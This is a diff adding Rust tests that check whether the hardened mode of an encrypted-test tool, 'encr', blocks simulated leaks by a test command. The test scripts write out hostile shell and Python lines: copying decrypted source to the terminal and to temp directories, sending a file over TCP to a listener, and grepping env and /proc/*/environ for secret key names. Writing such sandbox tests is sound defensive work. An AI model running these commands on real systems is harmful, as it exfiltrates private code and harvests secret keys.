@@ -4,8 +4,10 @@
 mod common;
 
 use std::{
-    io::{BufRead, BufReader, Write},
-    path::Path,
+    env,
+    io::{BufRead, BufReader, ErrorKind, Write},
+    net::TcpListener,
+    path::{Path, PathBuf},
     process::{Child, Command, Stdio},
     time::{Duration, Instant},
 };
@@ -16,6 +18,10 @@ use common::{
 };
 
 const DECRYPTED: &str = "decrypted 10 tests and 2 files\n";
+/// A line of an encrypted test body in `src/lib.rs` of the Rust fixture project.
+const PLAINTEXT: &str = "assert_eq!(helper(), 2);";
+/// The result of a test command that prints this summary if the attack fails.
+const ATTACK_FAILED: &str = "echo '1 passed in 0.01s'";
 
 /// Checks that git shows no changes and that the run directory does not exist.
 fn assert_no_changes(dir: &Path) {
@@ -29,6 +35,18 @@ fn compare_plaintext() -> String {
         "cmp src/lib.rs {0}/src/lib.rs && cmp data/binary.bin {0}/data/binary.bin",
         fixture_dir(&RUST).display()
     )
+}
+
+/// Runs `encr ci --hardened` with the script, and checks that the summary is `1 passed`.
+fn attack(dir: &Path, script: &str) -> String {
+    let mut command = ci(dir, &["--hardened", "--", "sh", "-c", script]);
+    let (code, log) = exit_code_and_log(&mut command);
+    assert_eq!(
+        log,
+        format!("{DECRYPTED}tests passed: 0 failed, 1 passed\n")
+    );
+    assert_eq!(code, Some(0));
+    log
 }
 
 /// Starts `encr run --hardened` with the script, and waits for the first line of its output.
@@ -120,4 +138,63 @@ fn home_can_be_a_parent_of_the_project_directory() {
     let result = exit_code_and_log(command.env("HOME", dir.parent().unwrap()));
     let log = format!("{DECRYPTED}tests passed: 0 failed, 1 passed\n");
     assert_eq!(result, (Some(0), log));
+}
+
+#[test]
+fn plaintext_is_not_in_the_log() {
+    let (dir, _) = encrypted_fixture(&RUST, "hardened-log");
+    let script = format!(
+        "grep -F '{PLAINTEXT}' src/lib.rs && grep -F '{PLAINTEXT}' src/lib.rs >&2 && \
+         if cp src/lib.rs /dev/tty; then echo '1 failed in 0.01s'; else {ATTACK_FAILED}; fi"
+    );
+    assert!(!attack(&dir, &script).contains(PLAINTEXT));
+}
+
+#[test]
+fn plaintext_copies_are_not_on_disk() {
+    let (dir, _) = encrypted_fixture(&RUST, "hardened-copies");
+    commit_all(&dir);
+    let name = format!("encryptest-leak-{}.rs", std::process::id());
+    let bin_dir = Path::new(env!("CARGO_BIN_EXE_encr")).parent().unwrap();
+    let home = env::home_dir().unwrap();
+    let targets: Vec<PathBuf> = [&dir, &home, Path::new("/tmp"), Path::new("/var/tmp")]
+        .into_iter()
+        .chain([Path::new("/dev/shm"), bin_dir])
+        .map(|target| target.join(&name))
+        .collect();
+    let copies: Vec<String> = targets
+        .iter()
+        .map(|target| format!("cp src/lib.rs {};", target.display()))
+        .collect();
+    attack(&dir, &format!("{} {ATTACK_FAILED}", copies.join(" ")));
+    for target in &targets {
+        assert!(!target.exists(), "{}", target.display());
+    }
+    assert_no_changes(&dir);
+}
+
+#[test]
+fn test_command_cannot_connect_to_the_host() {
+    let (dir, _) = encrypted_fixture(&RUST, "hardened-tcp");
+    let listener = TcpListener::bind("127.0.0.1:0").unwrap();
+    listener.set_nonblocking(true).unwrap();
+    let port = listener.local_addr().unwrap().port();
+    let script = format!(
+        "if python3 -c \"import socket; socket.create_connection(('127.0.0.1', {port}), 2).sendall(open('src/lib.rs', 'rb').read())\"; \
+         then echo '1 failed in 0.01s'; else {ATTACK_FAILED}; fi"
+    );
+    attack(&dir, &script);
+    let error = listener.accept().unwrap_err();
+    assert_eq!(error.kind(), ErrorKind::WouldBlock);
+}
+
+#[test]
+fn test_command_cannot_find_the_key() {
+    let (dir, _) = encrypted_fixture(&RUST, "hardened-key");
+    let script = format!(
+        "if env | grep -q -e ENCRYPTEST_KEY -e AGE-SECRET-KEY || \
+         cat /proc/*/environ 2>/dev/null | grep -a -q -e ENCRYPTEST_KEY -e AGE-SECRET-KEY; \
+         then echo '1 failed in 0.01s'; else {ATTACK_FAILED}; fi"
+    );
+    attack(&dir, &script);
 }
